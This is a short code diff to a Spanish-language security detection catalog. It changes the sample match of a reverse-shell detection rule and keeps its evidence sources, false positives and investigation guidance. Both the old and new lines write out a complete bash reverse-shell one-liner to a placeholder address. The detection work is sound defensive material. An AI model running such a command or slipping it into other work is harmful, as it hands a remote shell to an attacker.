@@ -60,7 +60,7 @@ BUILTIN_DETECTION_CATALOG: dict[str, BuiltinDetectionDefinition] = {
         default_enabled=True,
         evidence="Historial de shell, auditd execve, procesos de UAC live response, procesos de Windows con command line.",
         fields_consulted=("process.command_line", "tags", "suspicious_reasons"),
-        example_match="bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+        example_match="bash -i >& /dev/tcp/192.0.2.10/4444 0>&1",
         false_positives="Pruebas de pentesting autorizadas o laboratorios.",
         investigation_guidance="Identificar IP/puerto remoto, usuario, hora y proceso padre; buscar conexiones y comandos posteriores en la misma sesión.",
     ),
